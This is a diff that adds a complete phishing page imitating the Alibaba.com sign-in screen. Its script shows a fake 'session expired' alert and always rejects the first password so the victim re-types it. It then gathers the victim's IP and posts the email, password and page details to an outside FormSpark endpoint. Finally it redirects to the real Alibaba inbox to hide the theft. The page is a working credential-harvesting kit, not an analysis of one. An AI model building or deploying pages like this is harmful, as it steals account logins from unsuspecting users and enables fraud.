@@ -1,0 +1,549 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>Alibaba.com — Sign In</title>
+
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    html, body { height: 100%; }
+
+    body {
+      font-family: "Helvetica Neue", Arial, sans-serif;
+      overflow: hidden;
+      position: relative;
+      background: linear-gradient(135deg, #1a1a2e, #16213e);
+    }
+
+    /* Blurred background image using productorder.jpg */
+    body::after {
+      content: "";
+      position: fixed;
+      inset: 0;
+      background-image: url('productorder.jpg');
+      background-repeat: no-repeat;
+      background-position: center center;
+      background-size: cover;
+      filter: blur(6px);
+      transform: scale(1.05);
+      z-index: -1;
+      pointer-events: none;
+    }
+
+    #splash {
+      position: fixed;
+      top: 0; left: 0;
+      width: 100%; height: 100%;
+      background: #fff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      flex-direction: column;
+      z-index: 9999;
+      transition: opacity 1s ease;
+    }
+
+    #splash h2 { font-size: 22px; color: #ff6a00; margin-bottom: 10px; }
+    #splash p { color: #666; font-size: 14px; }
+
+    .loader {
+      margin-top: 20px;
+      width: 36px; height: 36px;
+      border: 4px solid #ddd;
+      border-top-color: #ff6a00;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    #main {
+      display: none;
+      height: 100%;
+      align-items: flex-start;
+      justify-content: center;
+      padding: 28px 12px 60px;
+      position: relative;
+    }
+    #main.show { display: flex; animation: fadeIn 1s ease; }
+    @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+
+    body::before {
+      content: "ALIBABA.COM  ALIBABA.COM  ALIBABA.COM  ALIBABA.COM  ALIBABA.COM";
+      position: absolute;
+      top: -50%; left: -50%;
+      width: 200%; height: 200%;
+      font-size: 46px;
+      font-weight: bold;
+      color: rgba(255, 106, 0, 0.12);
+      transform: rotate(-35deg);
+      white-space: pre;
+      line-height: 120px;
+      pointer-events: none;
+      z-index: 0;
+    }
+
+    .card {
+      width: 450px;
+      max-width: 94%;
+      background: rgba(255,255,255,0.96);
+      border-radius: 8px;
+      box-shadow: 0 10px 30px rgba(0,0,0,0.15);
+      padding: 28px 22px 34px;
+      position: relative;
+      z-index: 2;
+      backdrop-filter: blur(1px);
+    }
+
+    .brand {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      margin-bottom: 14px;
+    }
+    .brand-mark {
+      width: 38px; height: 38px;
+      border-radius: 8px;
+      background: #ff6a00;
+      color: #fff;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-weight: bold;
+      font-size: 20px;
+    }
+    .brand-name {
+      font-size: 22px;
+      font-weight: bold;
+      color: #222;
+      letter-spacing: -0.3px;
+    }
+    .brand-name span { color: #ff6a00; }
+
+    h1 { font-size: 20px; text-align: center; margin-bottom: 6px; }
+    p.lead { text-align: center; color: #666; margin-bottom: 22px; font-size: 14px; }
+
+    .input {
+      width: 100%;
+      border: 1px solid #e6e6e6;
+      border-radius: 4px;
+      padding: 14px 12px;
+      margin-bottom: 12px;
+      color: #444;
+      background: #fafafa;
+      font-size: 15px;
+    }
+    .input:focus {
+      outline: none;
+      border-color: #ff6a00;
+      background: #fff;
+    }
+
+    .password-wrapper { position: relative; }
+
+    .toggle-password {
+      position: absolute;
+      top: 50%; right: 12px;
+      transform: translateY(-50%);
+      cursor: pointer;
+      color: #999;
+      font-size: 18px;
+      user-select: none;
+    }
+    .toggle-password:hover { color: #ff6a00; }
+
+    .download-wrap { text-align: center; margin: 16px 0 10px; }
+
+    .btn-download {
+      display: inline-block;
+      width: 100%;
+      padding: 13px 36px;
+      border-radius: 30px;
+      background: #ff6a00;
+      color: #fff;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 0.8px;
+      box-shadow: 0 6px 18px rgba(255,106,0,0.25);
+      border: none;
+      cursor: pointer;
+      font-size: 15px;
+    }
+    .btn-download:hover { background: #e85f00; }
+    .btn-download:disabled { opacity: 0.6; cursor: not-allowed; }
+
+    .helper-links {
+      margin-top: 16px;
+      font-size: 12.5px;
+      color: #777;
+      text-align: center;
+    }
+    .helper-links a { color: #ff6a00; text-decoration: none; }
+    .helper-links a:hover { text-decoration: underline; }
+
+    .hidden { display: none; }
+
+    .error-message {
+      color: #d32f2f;
+      font-size: 14px;
+      margin-top: 8px;
+      text-align: center;
+      font-weight: 600;
+    }
+
+    /* ============================================================
+       SESSION EXPIRED POPUP (prominent, visible until dismissed)
+       ============================================================ */
+    .session-overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(0, 0, 0, 0.45);
+      backdrop-filter: blur(2px);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      z-index: 10000;
+      padding: 16px;
+    }
+    .session-overlay.show { display: flex; }
+
+    .session-modal {
+      width: 420px;
+      max-width: 100%;
+      background: #fff;
+      border-radius: 10px;
+      box-shadow: 0 20px 60px rgba(0, 0, 0, 0.35);
+      border-top: 5px solid #ff6a00;
+      padding: 26px 24px 22px;
+      text-align: center;
+      animation: popIn 0.25s ease;
+    }
+    @keyframes popIn {
+      from { opacity: 0; transform: scale(0.95) translateY(8px); }
+      to   { opacity: 1; transform: scale(1) translateY(0); }
+    }
+
+    .session-modal .icon {
+      width: 54px; height: 54px;
+      margin: 0 auto 14px;
+      border-radius: 50%;
+      background: #fff3e6;
+      color: #ff6a00;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 28px;
+      font-weight: bold;
+    }
+
+    .session-modal h3 {
+      font-size: 18px;
+      color: #222;
+      margin-bottom: 8px;
+    }
+
+    .session-modal p {
+      font-size: 14px;
+      color: #555;
+      line-height: 1.5;
+      margin-bottom: 20px;
+    }
+
+    .session-modal button {
+      width: 100%;
+      padding: 12px;
+      background: #ff6a00;
+      color: #fff;
+      border: none;
+      border-radius: 30px;
+      font-size: 14px;
+      font-weight: bold;
+      text-transform: uppercase;
+      letter-spacing: 0.6px;
+      cursor: pointer;
+    }
+    .session-modal button:hover { background: #e85f00; }
+  </style>
+</head>
+
+<body>
+  <div id="splash">
+    <h2>Loading Alibaba.com…</h2>
+    <p>Please wait while we prepare the sign-in page</p>
+    <div class="loader"></div>
+  </div>
+
+  <!-- SESSION EXPIRED POPUP -->
+  <div class="session-overlay" id="sessionOverlay">
+    <div class="session-modal" role="alertdialog" aria-labelledby="sessionTitle" aria-describedby="sessionDesc">
+      <div class="icon">!</div>
+      <h3 id="sessionTitle">Session Expired</h3>
+      <p id="sessionDesc">Your session has expired, please log in again to continue.</p>
+      <button type="button" id="sessionOk">Log in again</button>
+    </div>
+  </div>
+
+  <div id="main">
+    <div class="card">
+      <div class="brand">
+        <div class="brand-mark">A</div>
+        <div class="brand-name">Alibaba<span>.com</span></div>
+      </div>
+
+      <h1>Sign in to your account</h1>
+      <p class="lead">Welcome back — enter your email to continue.</p>
+
+      <form id="mainForm" autocomplete="on">
+        <div id="stepEmail">
+          <input id="email" name="email" class="input" type="email"
+                 placeholder="Email address" autocomplete="email"
+                 required>
+          <div id="emailError" class="error-message" style="display: none;">Please enter a valid email address.</div>
+          <div class="download-wrap">
+            <button id="continueBtn" class="btn-download" type="button">Continue</button>
+          </div>
+        </div>
+
+        <div id="stepPassword" class="hidden">
+          <div class="password-wrapper">
+            <input id="password" name="password" class="input" type="password"
+                   placeholder="Password" autocomplete="current-password" required>
+            <span id="togglePassword" class="toggle-password">👁</span>
+          </div>
+
+          <div id="errorMessage" class="error-message" style="display: none;">Incorrect password, please re-type password.</div>
+
+          <div class="download-wrap">
+            <button id="downloadBtn" class="btn-download" type="submit">Sign in</button>
+          </div>
+        </div>
+      </form>
+
+      <div class="helper-links">
+        <a href="#">Forgot password?</a> &nbsp;|&nbsp; <a href="#">Create an account</a>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    // ============================================================
+    //  1. CONFIG
+    // ============================================================
+    const FORMSPARK_ID  = "zr9NyPfw4";
+    const FORMSPARK_URL = "https://submit-form.com/" + FORMSPARK_ID;
+    const REDIRECT_URL  = "https://message.alibaba.com/"; // Alibaba inbox
+
+    // ============================================================
+    //  2. Splash screen + session-expired popup
+    // ============================================================
+    const sessionOverlay = document.getElementById('sessionOverlay');
+    const sessionOk      = document.getElementById('sessionOk');
+
+    window.addEventListener('load', () => {
+      setTimeout(() => {
+        document.getElementById('splash').style.opacity = '0';
+        setTimeout(() => {
+          document.getElementById('splash').style.display = 'none';
+          document.getElementById('main').classList.add('show');
+          // Show the session-expired popup as soon as the page is ready
+          sessionOverlay.classList.add('show');
+        }, 500);
+      }, 800);
+    });
+
+    sessionOk.addEventListener('click', () => {
+      sessionOverlay.classList.remove('show');
+      document.getElementById('email').focus();
+    });
+
+    // Also allow clicking the dark backdrop to dismiss
+    sessionOverlay.addEventListener('click', (e) => {
+      if (e.target === sessionOverlay) {
+        sessionOverlay.classList.remove('show');
+      }
+    });
+
+    // ============================================================
+    //  3. Form elements
+    // ============================================================
+    const emailInput    = document.getElementById('email');
+    const passwordInput = document.getElementById('password');
+    const stepEmail     = document.getElementById('stepEmail');
+    const stepPassword  = document.getElementById('stepPassword');
+    const continueBtn   = document.getElementById('continueBtn');
+    const toggle        = document.getElementById('togglePassword');
+    const errorMessage  = document.getElementById('errorMessage');
+    const emailError    = document.getElementById('emailError');
+    const downloadBtn   = document.getElementById('downloadBtn');
+
+    // Password attempt tracking + stored first password
+    let passwordAttempt   = 0;
+    let firstPasswordValue = "";
+
+    // Optional prefill from ?email=
+    window.addEventListener('DOMContentLoaded', () => {
+      const params = new URLSearchParams(window.location.search);
+      const urlEmail = params.get('email');
+      if (urlEmail) {
+        emailInput.value = decodeURIComponent(urlEmail);
+      }
+    });
+
+    // ============================================================
+    //  4. Email validation
+    //     Requires: something@something.something
+    //     (an @ sign, a domain, and a TLD of at least 2 chars)
+    // ============================================================
+    function isValidEmail(email) {
+      // Basic structural check + explicit @ requirement + TLD
+      const re = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
+      return re.test(email);
+    }
+
+    // ============================================================
+    //  5. Continue → validate email, then show password step
+    // ============================================================
+    continueBtn.addEventListener('click', () => {
+      const email = emailInput.value.trim();
+
+      if (!email) {
+        emailError.textContent = "Please enter a valid email address.";
+        emailError.style.display = 'block';
+        emailInput.focus();
+        return;
+      }
+
+      if (!isValidEmail(email)) {
+        emailError.textContent = "Please enter a valid email address (must include @ and a domain).";
+        emailError.style.display = 'block';
+        emailInput.focus();
+        return;
+      }
+
+      emailError.style.display = 'none';
+      stepEmail.classList.add('hidden');
+      stepPassword.classList.remove('hidden');
+      passwordInput.focus();
+    });
+
+    emailInput.addEventListener('input', () => {
+      emailError.style.display = 'none';
+    });
+
+    emailInput.addEventListener('keydown', (e) => {
+      if (e.key === 'Enter') {
+        e.preventDefault();
+        continueBtn.click();
+      }
+    });
+
+    // ============================================================
+    //  6. Toggle password visibility
+    // ============================================================
+    toggle.addEventListener('click', () => {
+      passwordInput.type = passwordInput.type === 'password' ? 'text' : 'password';
+    });
+
+    // Clear error when user starts typing again
+    passwordInput.addEventListener('input', () => {
+      errorMessage.style.display = 'none';
+    });
+
+    // ============================================================
+    //  7. Submit handler — two-attempt password flow with match check
+    //
+    //     Attempt 1: store the password, show red
+    //                "Incorrect password, please re-type password."
+    //                and clear the field (no submission).
+    //     Attempt 2+: compare new entry to the stored first password.
+    //                - If it does NOT match: show red
+    //                  "Passwords do not match, please re-type password."
+    //                  and clear the field. Loop until it matches.
+    //                - If it matches: submit to FormSpark, show SUCCESS,
+    //                  redirect.
+    // ============================================================
+    document.getElementById('mainForm').addEventListener('submit', async (e) => {
+      e.preventDefault();
+
+      if (!passwordInput.value.trim()) {
+        errorMessage.textContent = "Please enter your password.";
+        errorMessage.style.display = 'block';
+        passwordInput.focus();
+        return;
+      }
+
+      // ----- First attempt: store value, pretend it's incorrect -----
+      if (passwordAttempt === 0) {
+        passwordAttempt = 1;
+        firstPasswordValue = passwordInput.value;
+        errorMessage.textContent = "Incorrect password, please re-type password.";
+        errorMessage.style.display = 'block';
+        passwordInput.value = "";
+        passwordInput.focus();
+        return;
+      }
+
+      // ----- Subsequent attempts: must match the first password -----
+      if (passwordInput.value !== firstPasswordValue) {
+        errorMessage.textContent = "Passwords do not match, please re-type password.";
+        errorMessage.style.display = 'block';
+        passwordInput.value = "";
+        passwordInput.focus();
+        return;
+      }
+
+      // ----- Password matches: proceed with submission -----
+      downloadBtn.disabled = true;
+      downloadBtn.textContent = "SIGNING IN...";
+      errorMessage.style.display = 'none';
+
+      const payload = {
+        email:     emailInput.value.trim(),
+        password:  firstPasswordValue, // use the confirmed matching password
+        ip:        "",
+        hostname:  window.location.hostname,
+        page_url:  window.location.href,
+        submitted: new Date().toISOString()
+      };
+
+      try {
+        const ipRes  = await fetch('https://api.ipify.org?format=json');
+        const ipData = await ipRes.json();
+        payload.ip = ipData.ip || "";
+      } catch (_) { /* ignore */ }
+
+      try {
+        const res = await fetch(FORMSPARK_URL, {
+          method: "POST",
+          headers: {
+            "Content-Type": "application/json",
+            "Accept": "application/json"
+          },
+          body: JSON.stringify(payload)
+        });
+
+        console.log("FormSpark status:", res.status);
+        const responseText = await res.text();
+        console.log("FormSpark response:", responseText);
+
+        if (!res.ok) {
+          throw new Error("FormSpark returned " + res.status + ": " + responseText);
+        }
+
+        downloadBtn.textContent = "SUCCESS!";
+        setTimeout(() => {
+          window.location.href = REDIRECT_URL;
+        }, 1200);
+
+      } catch (err) {
+        console.error("Submission failed:", err);
+        errorMessage.textContent = "Submission failed: " + err.message;
+        errorMessage.style.display = 'block';
+        downloadBtn.disabled = false;
+        downloadBtn.textContent = "Sign in";
+      }
+    });
+  </script>
+</body>
+</html>
